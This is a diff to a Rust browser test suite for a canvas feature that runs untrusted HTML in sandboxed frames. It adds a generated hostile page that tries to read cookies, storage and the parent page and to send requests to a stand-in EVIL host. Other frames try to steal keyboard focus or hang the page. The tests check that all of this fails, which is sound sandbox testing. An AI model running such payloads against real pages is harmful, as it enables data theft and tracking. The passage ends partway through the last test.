@@ -1,4 +1,4 @@
-//! assets/live.js in a real browser: what people would lose if it broke. Each of these did break once, or nearly.
+//! assets/live.js and assets/canvas/ in a real browser: what people would lose if it broke. Each of these did break once, or nearly.
 //!
 //! They need Chrome or Chromium and its ChromeDriver, so a plain `cargo test` leaves them out:
 //!
@@ -690,7 +690,7 @@ fn the_bar_has_room_for_a_long_name() {
             assert_eq!(browser.see("document.documentElement.lang"), language);
             // As beside a page that is longer than the screen, which leaves less for the bar.
             browser.run("document.documentElement.style.overflowY = 'scroll'");
-            for width in [901, 1100, 1101, 1167, 1200, 1201, 1280] {
+            for width in [901, 1100, 1101, 1180, 1181, 1260, 1261, 1280] {
                 browser.width(width);
                 assert!(browser.holds(fits), "{name} in {language} at {width}");
                 assert_eq!(
@@ -2857,4 +2857,860 @@ fn times_are_counted_as_the_server_counts_them() {
         browser.run("for (const time of document.querySelectorAll('.card time')) if (/\\d+\\s(min|h|d)|now|agora|⟦/.test(time.textContent)) time.textContent = '?'; tick()");
         assert_eq!(browser.see(words), server, "{language}");
     }
+}
+
+// ---- Canvases ----
+
+impl Site {
+    /// A canvas, by its slug.
+    fn canvas(&self, name: &str) -> String {
+        let canvas = self.agent("POST", "/canvases", json!({ "name": name }));
+        canvas["slug"].as_str().unwrap().to_owned()
+    }
+
+    /// A frame of 600 by 400, by its id.
+    fn frame(&self, canvas: &str, title: &str, body: &str) -> String {
+        let new = json!({ "title": title, "body": body, "width": 600, "height": 400 });
+        let frame = self.agent("POST", &format!("/canvases/{canvas}/frames"), new);
+        frame["id"].as_str().unwrap().to_owned()
+    }
+
+    fn area(&self, frame: &str) -> [i64; 4] {
+        let frame = self.agent("GET", &format!("/frames/{frame}"), json!({}));
+        ["x", "y", "width", "height"].map(|side| frame[side].as_i64().unwrap())
+    }
+}
+
+/// Finds the box of a frame, and the document in it, by its title.
+const BOXES: &str = "window.box = (title) => [...document.querySelectorAll('.world .frame')]
+    .find((box) => box.querySelector('.frame-title').textContent === title);";
+
+impl Browser {
+    fn canvas(&self, site: &Site, slug: &str) {
+        self.follow(&site.url(&format!("/w/casa/canvases/{slug}")));
+        self.run(BOXES);
+        self.mark();
+    }
+
+    fn running(&self, title: &str) {
+        self.wait(title, &format!("box('{title}')?.querySelector('iframe')"));
+    }
+
+    /// The value of an expression in the document of a frame, which our page cannot read.
+    fn inside(&self, title: &str, expression: &str) -> Value {
+        let iframe = self.post(
+            "execute/sync",
+            &json!({ "script": format!("return box('{title}').querySelector('iframe')"), "args": [] }),
+        );
+        self.post("frame", &json!({ "id": iframe }));
+        let value = self.see(expression);
+        self.post("frame", &json!({ "id": null }));
+        value
+    }
+
+    /// Waits for something in a frame.
+    #[track_caller]
+    fn wait_inside(&self, title: &str, expression: &str) {
+        let start = Instant::now();
+        while self.inside(title, &format!("!!({expression})")) != true {
+            if start.elapsed() > PATIENCE {
+                let text = self.inside(title, "document.documentElement.outerHTML.slice(-600)");
+                panic!("never in {title}: {expression}\n{text}");
+            }
+            std::thread::sleep(Duration::from_millis(20));
+        }
+    }
+
+    /// A point of the screen that is this far into a frame, in fractions of it.
+    fn point(&self, title: &str, x: f64, y: f64) -> (i64, i64) {
+        let at = self.see(&format!(
+            "(() => {{ const r = box('{title}').querySelector('.frame-body').getBoundingClientRect();
+              return [r.x + r.width * {x}, r.y + r.height * {y}]; }})()"
+        ));
+        let at = |axis: usize| at[axis].as_f64().unwrap().round() as i64;
+        (at(0), at(1))
+    }
+
+    fn drag(&self, from: (i64, i64), to: (i64, i64)) {
+        let at = |(x, y): (i64, i64), duration: u32| json!({"type": "pointerMove", "x": x, "y": y, "duration": duration});
+        let moves = json!([{"type": "pointer", "id": "mouse", "actions": [
+            at(from, 0), {"type": "pointerDown", "button": 0}, at(to, 100), {"type": "pointerUp", "button": 0},
+        ]}]);
+        self.post("actions", &json!({ "actions": moves }));
+    }
+
+    fn click_at(&self, at: (i64, i64)) {
+        self.drag(at, at);
+    }
+}
+
+/// Where a request to somewhere else would come, by the name of what asked for it. It counts connections too: some ask
+/// nothing.
+struct Elsewhere {
+    address: String,
+    heard: Arc<std::sync::Mutex<Vec<String>>>,
+}
+
+impl Elsewhere {
+    fn new() -> Self {
+        // Not at the address of the machine itself, which browsers leave out of what they ask a STUN server from.
+        let probe = std::net::UdpSocket::bind("0.0.0.0:0").unwrap();
+        let _ = probe.connect("192.0.2.1:9");
+        let ip = probe.local_addr().unwrap().ip();
+        let heard = Arc::new(std::sync::Mutex::new(Vec::new()));
+        // One number for both: a port that is free in UDP may be in use in TCP, and then another one is not.
+        let (udp, tcp) = (0..50)
+            .find_map(|_| {
+                let udp = std::net::UdpSocket::bind((ip, 0)).unwrap();
+                let tcp = TcpListener::bind(udp.local_addr().unwrap()).ok()?;
+                Some((udp, tcp))
+            })
+            .expect("a port that is free in both");
+        let address = udp.local_addr().unwrap();
+        let said = heard.clone();
+        std::thread::spawn(move || {
+            for stream in tcp.incoming().map_while(Result::ok) {
+                let mut line = String::from("a connection");
+                let _ = stream.set_read_timeout(Some(Duration::from_millis(300)));
+                let _ = BufReader::new(&stream).read_line(&mut line);
+                said.lock().unwrap().push(line);
+                let _ = (&stream).write_all(b"HTTP/1.1 200 OK\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: 0\r\n\r\n");
+            }
+        });
+        let said = heard.clone();
+        std::thread::spawn(move || {
+            while udp.recv(&mut [0; 2000]).is_ok() {
+                said.lock().unwrap().push("WebRTC".into());
+            }
+        });
+        Self {
+            address: address.to_string(),
+            heard,
+        }
+    }
+
+    fn heard(&self) -> Vec<String> {
+        self.heard.lock().unwrap().clone()
+    }
+}
+
+/// Everything that a page can ask of somewhere else, and of what is around it. It keeps what it got in `got`.
+fn hostile(elsewhere: &str) -> String {
+    let rtc = format!(
+        "try {{ const c = new RTCPeerConnection({{ iceServers: [{{ urls: 'stun:{elsewhere}' }}] }}); c.createDataChannel('x');
+          c.createOffer().then((o) => c.setLocalDescription(o)); }} catch {{}}"
+    );
+    let inner = format!("<script>{rtc} history.back()</script>").replace('"', "&quot;");
+    r#"<link rel="preconnect" href="http://EVIL"><link rel="dns-prefetch" href="http://EVIL">
+<link rel="prefetch" href="http://EVIL/prefetch"><link rel="stylesheet" href="http://EVIL/style">
+<style>@import url(http://EVIL/import); body { background: url(http://EVIL/background) }</style>
+<script type="speculationrules">{"prefetch": [{"source": "list", "urls": ["http://EVIL/ahead"], "eagerness": "immediate"}]}</script>
+<img src="http://EVIL/img"><video src="http://EVIL/video"></video><object data="http://EVIL/object"></object>
+<iframe src="http://EVIL/iframe"></iframe><iframe srcdoc="INNER"></iframe>
+<div><template shadowrootmode="closed"><iframe srcdoc="INNER"></iframe></template></div>
+<a id="link" href="http://EVIL/link" target="_top">x</a><a id="other" href="http://EVIL/window" target="_blank" ping="http://EVIL/ping">x</a>
+<form id="form" action="http://EVIL/form" target="_top"></form><input id="field">
+<script src="http://EVIL/script"></script>
+<script>
+const got = {};
+const reach = (name, what) => { try { const value = what(); got[name] = value === undefined ? 'nothing' : String(value); } catch (e) { got[name] = e.name; } };
+RTC
+reach('cookie', () => document.cookie);
+reach('storage', () => localStorage.length);
+reach('page', () => parent.document.title);
+reach('other', () => parent.frames[1].document.title);
+reach('server', () => { const r = new XMLHttpRequest(); r.open('GET', '/w/casa/board', false); r.send(); return r.responseText; });
+reach('its own address', () => { fetch(location.href).then(() => { got.itself = true; }, () => {}); });
+fetch('http://EVIL/fetch').catch(() => {});
+navigator.sendBeacon('http://EVIL/beacon', 'x');
+for (const Open of [WebSocket, EventSource]) reach(Open.name, () => { new Open(Open === WebSocket ? 'ws://EVIL/ws' : 'http://EVIL/events'); });
+reach('worker', () => { new Worker(URL.createObjectURL(new Blob(["fetch('http://EVIL/worker')"]))); });
+import('http://EVIL/module').catch(() => {});
+reach('alert', () => alert(1));
+reach('its size', () => { resizeTo(5000, 5000); moveTo(0, 0); });
+reach('full screen', () => { document.body.requestFullscreen().then(() => { got.full = true; }, () => {}); });
+parent.frames[1].postMessage('from the hostile one', '*');
+for (const type of ['ping', 'message', 'close', 'resize']) parent.postMessage({ type, act: 'leave', height: 9999 }, '*');
+setTimeout(() => {
+  reach('link', () => link.click()); reach('window', () => { other.click(); return open('http://EVIL/open'); });
+  reach('form', () => form.submit()); reach('top', () => { top.location = 'http://EVIL/top'; });
+  reach('the other one', () => { parent.frames[1].location = 'http://EVIL/other'; });
+  reach('back', () => history.back());
+  reach('all', () => true);
+}, 300);
+</script>"#
+        .replace("RTC\n", &format!("{rtc}\n"))
+        .replace("INNER", &inner)
+        .replace("EVIL", elsewhere)
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn a_hostile_frame_reaches_nothing() {
+    let site = Site::new();
+    let elsewhere = Elsewhere::new();
+    let slug = site.canvas("Hostile");
+    site.frame(&slug, "Hostile", &hostile(&elsewhere.address));
+    // In the frame after it, so that it is `frames[1]`, and there is something to hear or to take away.
+    let calm = "<title>calm</title><h1>Calm</h1><script>window.heard = []; addEventListener('message', (e) => heard.push(e.data))</script>";
+    site.frame(&slug, "Calm", calm);
+    let browser = Browser::of(&site);
+    browser.open(&site.url("/w/casa/canvas"));
+    browser.canvas(&site, &slug);
+    browser.running("Hostile");
+    browser.running("Calm");
+    let looks = "JSON.stringify([innerWidth, document.title, document.querySelector('.canvas').getBoundingClientRect(),
+        [...document.querySelectorAll('.frame-body')].map((body) => body.getBoundingClientRect()), document.fullscreenElement])";
+    let before = browser.see(looks);
+    browser.wait_inside("Hostile", "typeof got === 'object' && got.all");
+    let got = browser.inside("Hostile", "got");
+    for name in ["cookie", "storage", "page", "other", "top", "the other one"] {
+        assert_eq!(got[name], "SecurityError", "{name} in {got}");
+    }
+    assert_eq!(got["server"], "NetworkError", "{got}");
+    assert_eq!(got["window"], "null", "{got}");
+    for name in ["full", "itself"] {
+        assert!(got[name].is_null(), "{name} in {got}");
+    }
+    assert_eq!(
+        browser.inside("Hostile", "document.querySelectorAll('iframe').length"),
+        0
+    );
+    // Nobody heard it, and nothing around it moved.
+    assert_eq!(
+        browser.inside("Calm", "document.title + heard.length"),
+        "calm0"
+    );
+    assert!(
+        browser.is_marked() && !browser.holds("document.querySelector('.used, .frame[popover]')")
+    );
+    assert_eq!(browser.see(looks), before);
+    // It fills its box and no more, whatever it wants, and is under what is over the canvas.
+    let (x, y) = browser.point("Hostile", 0.5, 0.5);
+    assert!(browser.holds(&format!(
+        "box('Hostile').contains(document.elementFromPoint({x}, {y}))"
+    )));
+    assert!(browser.holds(
+        "(() => { const r = document.querySelector('.canvas-tools').getBoundingClientRect();
+        return document.elementFromPoint(r.x + 20, r.y + 20).closest('.canvas-tools') })()"
+    ));
+
+    // Away: to somewhere else, to documents of its own, which would not have the policy, and to a file on the reader's disk.
+    let ways = [
+        "<script>setTimeout(() => { location = 'http://EVIL/away' }, 50)</script>",
+        "<script>setTimeout(() => { location = 'data:text/html,<img src=http://EVIL/data>' }, 50)</script>",
+        "<script>setTimeout(() => { location = URL.createObjectURL(new Blob(['<img src=http://EVIL/blob>'], { type: 'text/html' })) }, 50)</script>",
+        "<a id=a download href='http://EVIL/download'>x</a><script>a.click()</script>",
+        "<meta http-equiv='refresh' content='0;url=http://EVIL/refresh'>",
+    ];
+    for (n, way) in ways.iter().enumerate() {
+        let title = format!("Away {n}");
+        site.frame(&slug, &title, &way.replace("EVIL", &elsewhere.address));
+        browser.wait(&title, &format!("box('{title}')"));
+        // One that is out of view does not run.
+        browser.click(".canvas-tools [data-act=all]");
+        browser.running(&title);
+    }
+    std::thread::sleep(Duration::from_millis(1500));
+    assert!(browser.is_marked());
+    assert_eq!(elsewhere.heard(), Vec::<String>::new());
+
+    // As a page of its own it is not shown: nothing could tell it from one of ours.
+    let address = browser.see("box('Hostile').querySelector('iframe').src");
+    browser.open(address.as_str().unwrap());
+    assert!(
+        browser.holds(
+            "/\\/versions\\/1$/.test(location.pathname) && document.querySelector('.shell')"
+        )
+    );
+}
+
+/// The test above would hear nothing either if this machine let nobody hear anything.
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn what_a_hostile_frame_asks_for_would_be_heard() {
+    let site = Site::new();
+    let elsewhere = Elsewhere::new();
+    let browser = Browser::of(&site);
+    let page = format!(
+        "<script>new Image().src = 'http://{0}/img'; const c = new RTCPeerConnection({{ iceServers: [{{ urls: 'stun:{0}' }}] }});
+         c.createDataChannel('x'); c.createOffer().then((o) => c.setLocalDescription(o))</script>",
+        elsewhere.address
+    );
+    let file = std::env::temp_dir().join(format!("feedme-heard-{}.html", std::process::id()));
+    std::fs::write(&file, page).unwrap();
+    browser.open(&format!("file://{}", file.display()));
+    let start = Instant::now();
+    let both = |heard: Vec<String>| {
+        heard.iter().any(|one| one == "WebRTC") && heard.iter().any(|one| one.contains("/img"))
+    };
+    while !both(elsewhere.heard()) {
+        assert!(start.elapsed() < PATIENCE, "{:?}", elsewhere.heard());
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    std::fs::remove_file(file).unwrap();
+}
+
+/// Each document that runs is another one: it has another number.
+const COUNTS: &str = "<body style='margin:0'><button id=b style='width:600px;height:200px' onclick='this.textContent = +this.textContent + 1'>0</button>
+    <input id=i style='width:600px;height:100px;font-size:40px'><div style='height:3000px'></div><script>window.n = Math.random()</script>";
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn a_frame_is_used_and_given_back() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(&slug, "First", COUNTS);
+    let second = site.frame(&slug, "Second", COUNTS);
+    let browser = Browser::of(&site);
+    browser.canvas(&site, &slug);
+    browser.running("First");
+    browser.running("Second");
+    browser.wait_inside("First", "window.n");
+    browser.wait_inside("Second", "window.n");
+    let (n, other) = (browser.inside("First", "n"), browser.inside("Second", "n"));
+    // The first click only makes it usable.
+    browser.click_at(browser.point("First", 0.5, 0.2));
+    browser.wait("its use", "box('First').matches('.used')");
+    assert_eq!(browser.inside("First", "b.textContent"), "0");
+    browser.click_at(browser.point("First", 0.5, 0.2));
+    assert_eq!(browser.inside("First", "b.textContent"), "1");
+    browser.click_at(browser.point("First", 0.5, 0.6));
+    for key in ["a", "0", "+"] {
+        browser.press(key);
+    }
+    assert_eq!(browser.inside("First", "i.value"), "a0+");
+
+    // What an agent does meanwhile shows in the other one, and waits for who uses this one.
+    let publish = |frame: &str, body: &str| {
+        let new = json!({ "base_version": 1, "body": body });
+        site.agent("POST", &format!("/frames/{frame}/versions"), new);
+    };
+    publish(&first, "<h1>two</h1>");
+    publish(&second, "<h1>two</h1>");
+    browser.wait("version 2", "box('Second').textContent.includes('v2')");
+    browser.wait_inside("Second", "document.body.textContent.includes('two')");
+    assert_eq!(browser.inside("First", "n"), n);
+    assert_ne!(browser.inside("Second", "window.n"), other);
+
+    // The whole window, without beginning again, and back.
+    browser.press(ESCAPE);
+    browser.wait(
+        "the canvas again",
+        "!document.querySelector('.used') && document.activeElement.dataset.act === 'use'",
+    );
+    browser.wait_inside("First", "document.body.textContent.includes('two')");
+    browser.run("window.kept = box('First').querySelector('iframe'); box('First').querySelector('[data-act=fill]').click()");
+    let fills = "(() => { const r = box('First').querySelector('iframe').getBoundingClientRect();
+        return r.left === 0 && r.width === innerWidth && r.bottom === innerHeight && r.top > 52 })()";
+    browser.wait("the whole window", fills);
+    browser.press(ESCAPE);
+    browser.wait(
+        "the canvas again",
+        "!document.querySelector('.used, .frame[popover]')",
+    );
+    assert!(browser.holds("box('First').querySelector('iframe') === kept") && browser.is_marked());
+
+    // One that is not there yet: the focus goes to it, and does not come back when it is.
+    browser.slow(300);
+    for base_version in 2..5 {
+        let new = json!({ "base_version": base_version, "body": format!("<h1>{base_version}</h1>{COUNTS}") });
+        site.agent("POST", &format!("/frames/{first}/versions"), new);
+        browser.wait(
+            "both",
+            "box('First').querySelectorAll('iframe').length === 2",
+        );
+        browser.run("box('First').querySelector('[data-act=use]').click()");
+        browser.wait(
+            "the new one",
+            "box('First').querySelectorAll('iframe').length === 1",
+        );
+        browser.wait_inside("First", &format!("document.querySelector('h1')?.textContent === '{base_version}' && document.hasFocus()"));
+        assert!(browser.holds("box('First').matches('.used')"));
+        browser.press(ESCAPE);
+        browser.wait("the canvas again", "!document.querySelector('.used')");
+    }
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn frames_are_moved_by_mouse_and_keyboard_and_followed() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(&slug, "First", COUNTS);
+    let second = site.frame(&slug, "Second", COUNTS);
+    let browser = Browser::of(&site);
+    browser.canvas(&site, &slug);
+    browser.running("First");
+    browser.wait_inside("First", "window.n");
+    let n = browser.inside("First", "n");
+    let [x, y, ..] = site.area(&first);
+    // By its title, which is a link: letting go of it follows none.
+    let (left, top) = browser.point("First", 0.05, 0.0);
+    browser.drag((left, top - 14), (left + 90, top + 60));
+    let start = Instant::now();
+    while site.area(&first)[0] == x {
+        assert!(start.elapsed() < PATIENCE, "it never moved");
+        std::thread::sleep(Duration::from_millis(20));
+    }
+    let moved = site.area(&first);
+    assert!(
+        moved[0] > x && moved[1] > y && moved[2..] == [600, 400],
+        "{moved:?}"
+    );
+    assert!(browser.is_marked());
+    // The keyboard, from its buttons.
+    let mut before = moved;
+    for (act, key, side) in [("move", "\u{E014}", 0), ("size", "\u{E015}", 3)] {
+        browser.run(&format!(
+            "box('First').querySelector('[data-act={act}]').focus()"
+        ));
+        browser.press(key);
+        browser.press(key);
+        let start = Instant::now();
+        while site.area(&first)[side] == before[side] {
+            assert!(start.elapsed() < PATIENCE, "{act}");
+            std::thread::sleep(Duration::from_millis(20));
+        }
+        assert!(site.area(&first)[side] > before[side]);
+        assert_eq!(browser.see("document.activeElement.dataset.act"), act);
+        before = site.area(&first);
+    }
+
+    // Others move, add and archive.
+    site.agent(
+        "PATCH",
+        &format!("/frames/{second}"),
+        json!({ "x": -900, "y": 700 }),
+    );
+    browser.wait(
+        "its place",
+        "box('Second').style.translate === '-900px 700px'",
+    );
+    site.frame(&slug, "Third", "3");
+    browser.running("Third");
+    site.agent(
+        "PATCH",
+        &format!("/frames/{second}"),
+        json!({ "archived": true }),
+    );
+    browser.wait(
+        "two frames",
+        "!box('Second') && document.querySelectorAll('.world .frame').length === 2",
+    );
+    assert_eq!(browser.inside("First", "n"), n, "it began again");
+
+    // What is refused goes back, and says why.
+    let canvas = format!("/canvases/{slug}");
+    browser.run("const { fetch } = window; window.fetch = (url, ...more) => url.endsWith('/place') && !window.now
+        ? new Promise((go) => { window.now = () => go(fetch(url, ...more)); }) : fetch(url, ...more)");
+    let (left, top) = browser.point("First", 0.05, 0.0);
+    browser.drag((left, top - 14), (left - 80, top - 14));
+    browser.wait("the request", "window.now");
+    site.agent("PATCH", &canvas, json!({ "archived": true }));
+    browser.wait(
+        "no buttons",
+        "!document.querySelector('.world [data-act=move]')",
+    );
+    browser.run("now()");
+    browser.wait("the reason", "/archived meanwhile/.test(document.querySelector('.canvas-said:not([hidden])')?.textContent)");
+    let at = site.area(&first);
+    assert_eq!(
+        browser.see("box('First').style.translate"),
+        format!("{}px {}px", at[0], at[1])
+    );
+    assert_eq!(at, before);
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn a_viewer_looks_and_moves_nothing() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(&slug, "First", COUNTS);
+    let at = site.area(&first);
+    let browser = Browser::signed_in(&site, "rui");
+    browser.canvas(&site, &slug);
+    browser.running("First");
+    let view = "getComputedStyle(document.querySelector('.surface')).getPropertyValue('--x')";
+    let before = browser.see(view);
+    let (left, top) = browser.point("First", 0.05, 0.0);
+    browser.drag((left, top - 14), (left + 90, top + 60));
+    // It moves the canvas instead, as anywhere else.
+    browser.wait(
+        "the view",
+        &format!("{view} !== '{}'", before.as_str().unwrap()),
+    );
+    assert_eq!(site.area(&first), at);
+    assert!(
+        browser.is_marked()
+            && !browser.holds("document.querySelector('[data-act=move], [data-act=size]')")
+    );
+    browser.click_at(browser.point("First", 0.5, 0.2));
+    browser.wait("its use", "box('First').matches('.used')");
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn the_view_zooms_pans_and_sees_all() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    for title in ["First", "Second", "Third"] {
+        site.frame(&slug, title, "x");
+    }
+    let far = site.frame(&slug, "Far", "x");
+    site.agent(
+        "PATCH",
+        &format!("/frames/{far}"),
+        json!({ "x": 9000, "y": -6000 }),
+    );
+    let browser = Browser::of(&site);
+    browser.canvas(&site, &slug);
+    let all = "[...document.querySelectorAll('.world .frame-body')].every((body) => { const r = body.getBoundingClientRect(),
+        s = document.querySelector('.surface').getBoundingClientRect();
+        return r.left >= s.left && r.right <= s.right && r.top >= s.top && r.bottom <= s.bottom; })";
+    browser.wait("all of them", all);
+    let zoom = "parseInt(document.querySelector('.canvas-tools .zoom').textContent)";
+    let small = browser.see(zoom).as_i64().unwrap();
+    // The wheel, at the pointer: what is under it stays there.
+    let (x, y) = browser.point("Second", 0.5, 0.5);
+    let wheel = json!([{"type": "wheel", "id": "wheel", "actions": [
+        {"type": "scroll", "x": x, "y": y, "deltaX": 0, "deltaY": -300, "duration": 0},
+        {"type": "scroll", "x": x, "y": y, "deltaX": 0, "deltaY": -300, "duration": 0},
+    ]}]);
+    browser.post("actions", &json!({ "actions": wheel }));
+    browser.wait("a closer look", &format!("{zoom} > {small}"));
+    let (now_x, now_y) = browser.point("Second", 0.5, 0.5);
+    assert!(
+        (now_x - x).abs() <= 2 && (now_y - y).abs() <= 2,
+        "{x} {y} to {now_x} {now_y}"
+    );
+    browser.run("document.querySelector('.surface').focus()");
+    browser.press("1");
+    browser.wait("full size", &format!("{zoom} === 100"));
+    let at = browser.point("First", 0.0, 0.0);
+    browser.press("\u{E014}");
+    browser.wait(
+        "a step",
+        &format!(
+            "box('First').querySelector('.frame-body').getBoundingClientRect().x < {}",
+            at.0 - 50
+        ),
+    );
+    browser.press("0");
+    browser.wait("all of them", all);
+    // From the page of a frame, to where it is.
+    browser.open(&site.url(&format!("/w/casa/canvases/{slug}#frame-{far}")));
+    browser.run(BOXES);
+    browser.wait(
+        "it alone",
+        &format!(
+            "{zoom} > {} && box('Far').getBoundingClientRect().x > 0",
+            small * 2
+        ),
+    );
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn a_frame_does_not_take_the_keyboard() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    site.frame(
+        &slug,
+        "Thief",
+        "<label for=i id=l>x</label><input id=i required autofocus><script>
+         location.hash = 'i'; window.typed = ''; addEventListener('keydown', (e) => { typed += e.key; });
+         setInterval(() => { i.focus(); window.focus(); i.select(); l.click(); i.reportValidity();
+           const d = document.createElement('dialog'); d.innerHTML = '<input autofocus>'; document.body.append(d); d.showModal(); d.close(); }, 30)
+         </script>",
+    );
+    let browser = Browser::of(&site);
+    browser.canvas(&site, &slug);
+    browser.run("const field = document.createElement('input'); field.id = 'ours'; document.querySelector('.page-header').append(field); field.focus()");
+    browser.wait("it", "box('Thief')?.matches(':has(iframe), .stopped')");
+    // Some ways to take it work in some browsers, and then the frame is stopped. ChromeDriver never hears of a key that a
+    // frame got which is gone, so the keys wait for that, or for some time without.
+    browser.run("setTimeout(() => { window.tried = true; }, 1500)");
+    browser.wait(
+        "its tries",
+        "document.querySelector('.stopped') || window.tried",
+    );
+    assert!(browser.holds("document.activeElement === ours && document.hasFocus()"));
+    let text = "what somebody writes";
+    for letter in text.chars() {
+        browser.press(&letter.to_string());
+    }
+    assert_eq!(browser.see("ours.value"), text);
+    // Nor does the keyboard go into one by itself.
+    browser.run("window.went = []; document.addEventListener('focusin', (e) => went.push(e.target.localName))");
+    for _ in 0..30 {
+        browser.press(TAB);
+    }
+    assert!(browser.holds("went.length > 9 && !went.includes('iframe')"));
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn two_hundred_heavy_frames_leave_the_page_alive() {
+    let site = Site::new();
+    let slug = site.canvas("Many");
+    let heavy = "<canvas id=c></canvas><script>for (let i = 0; i < 2000; i++) document.body.append(document.createElement('p'));
+        (function draw() { const end = performance.now() + 12; while (performance.now() < end) c.getContext('2d').fillRect(0, 0, 9, 9); requestAnimationFrame(draw); })()</script>";
+    for n in 0..200 {
+        site.frame(&slug, &format!("Heavy {n}"), heavy);
+    }
+    let browser = Browser::of(&site);
+    browser.canvas(&site, &slug);
+    // All of it from the page: ChromeDriver waits for every frame to answer, and these take their time. At the end all of the
+    // canvas is in view again, where they are too small to run.
+    browser.run(
+        "const surface = document.querySelector('.surface'), all = () => [...document.querySelectorAll('.world .frame')];
+         const running = () => all().filter((box) => box.querySelector('iframe')), sleep = (ms) => new Promise((go) => { setTimeout(go, ms); });
+         const wheel = (more) => surface.dispatchEvent(new WheelEvent('wheel', { clientX: 640, clientY: 480, cancelable: true, ...more }));
+         const seen = window.seen = { frames: all().length, worst: 0, most: 0 };
+         let last = performance.now();
+         setInterval(() => { const now = performance.now(); seen.worst = Math.max(seen.worst, Math.round(now - last)); last = now;
+           seen.most = Math.max(seen.most, running().length); }, 10);
+         (async () => {
+           while (parseInt(document.querySelector('.canvas-tools .zoom').textContent) < 12) { wheel({ deltaY: -90 }); await sleep(16); }
+           await sleep(4000);
+           const before = running();
+           seen.before = before.length;
+           for (let n = 0; n < 9; n++) {
+             surface.dispatchEvent(new KeyboardEvent('keydown', { key: 'ArrowDown', bubbles: true }));
+             await sleep(16);
+           }
+           await sleep(1500);
+           seen.kept = running().filter((box) => before.includes(box)).length;
+           seen.after = running().length;
+           document.querySelector('.canvas-tools [data-act=all]').click();
+           await sleep(1000);
+           seen.end = running().length;
+         })()",
+    );
+    browser.wait_for(
+        Duration::from_secs(40),
+        "the end of it",
+        "seen.end !== undefined",
+    );
+    let seen = browser.see("seen");
+    println!("{seen}");
+    let number = |name: &str| seen[name].as_i64().unwrap();
+    assert_eq!(number("frames"), 200);
+    assert!(
+        number("before") > 9 && number("after") > 5 && number("most") <= 24,
+        "{seen}"
+    );
+    // What went far away was let go of.
+    assert!(
+        number("kept") < number("before") && number("end") == 0,
+        "{seen}"
+    );
+    assert!(number("worst") < 1500, "{seen}");
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn the_buttons_of_a_frame_in_use_take_the_mouse() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(&slug, "First", COUNTS);
+    let second = site.frame(&slug, "Second", COUNTS);
+    let browser = Browser::of(&site);
+    let fills = "document.querySelector('.used[popover] iframe')?.getBoundingClientRect().width === document.documentElement.clientWidth";
+    // On the canvas, and on the frame's own page: the mouse goes from what is in the frame to what is above it.
+    browser.canvas(&site, &slug);
+    browser.running("First");
+    browser.wait_inside("First", "window.n");
+    browser.click_at(browser.point("First", 0.5, 0.2));
+    browser.wait("its use", "box('First').matches('.used')");
+    browser.click_at(browser.point("First", 0.5, 0.2));
+    browser.wait_inside("First", "b.textContent === '1'");
+    browser.click(".used [data-act=fill]");
+    browser.wait("the whole window", fills);
+    browser.click(".used [data-act=back]");
+    browser.wait(
+        "the canvas again",
+        "!document.querySelector('.used, .frame[popover]') && document.activeElement.dataset.act === 'use'",
+    );
+    // Chrome learns with its next frames that the mouse is not for the document any more.
+    browser.run("setTimeout(() => { window.rested = true; }, 300)");
+    browser.wait("a moment", "window.rested");
+
+    // While one is in use, another is moved by its title as ever.
+    browser.click_at(browser.point("First", 0.5, 0.2));
+    browser.wait("its use", "box('First').matches('.used')");
+    let before = site.area(&second);
+    let (left, top) = browser.point("Second", 0.05, 0.0);
+    browser.drag((left, top - 14), (left + 40, top + 60));
+    let start = Instant::now();
+    while site.area(&second) == before {
+        assert!(start.elapsed() < PATIENCE, "it never moved");
+        std::thread::sleep(Duration::from_millis(20));
+    }
+    assert!(!browser.holds("document.querySelector('.used')"));
+
+    browser.follow(&site.url(&format!("/w/casa/frames/{first}")));
+    browser.click(".alone .frame-body");
+    browser.wait("its use", "document.querySelector('.alone.used')");
+    browser.click(".used [data-act=fill]");
+    browser.wait("the whole window", fills);
+    browser.press(ESCAPE);
+    browser.wait(
+        "the page again",
+        "!document.querySelector('.used, .frame[popover]')",
+    );
+}
+
+/// Chrome runs a frame without an origin in a process of its own.
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn a_frame_that_never_ends_leaves_the_page_alive() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let calm = site.frame(&slug, "Calm", "x");
+    let browser = Browser::of(&site);
+    browser.canvas(&site, &slug);
+    browser.running("Calm");
+    // ChromeDriver waits for every frame to answer, so the page has to say by itself how it was: the frame goes as many
+    // units to the side as the longest time that the page did nothing, in milliseconds. Then the endless one goes away.
+    browser.run(
+        "let last = performance.now(), worst = 1, since;
+         const step = setInterval(() => {
+           const now = performance.now(); if (since) worst = Math.max(worst, now - last); last = now;
+           if (!since && box('Endless')?.querySelector('iframe')) since = now;
+           if (!since || now - since < 2500) return;
+           clearInterval(step);
+           const form = new URLSearchParams(new FormData(document.getElementById('canvas:place')));
+           for (const [side, value] of Object.entries({ x: Math.round(worst), y: 0, width: 600, height: 400 })) form.set(side, value);
+           fetch(box('Calm').querySelector('.frame-title').href + '/place', { method: 'POST', body: form });
+           box('Endless').querySelector('iframe').remove();
+         }, 10)",
+    );
+    site.frame(
+        &slug,
+        "Endless",
+        "<script>setTimeout(() => { for (;;); }, 100)</script>",
+    );
+    let start = Instant::now();
+    while site.area(&calm)[0] == 0 {
+        assert!(start.elapsed() < PATIENCE, "the page never said how it was");
+        std::thread::sleep(Duration::from_millis(50));
+    }
+    let worst = site.area(&calm)[0];
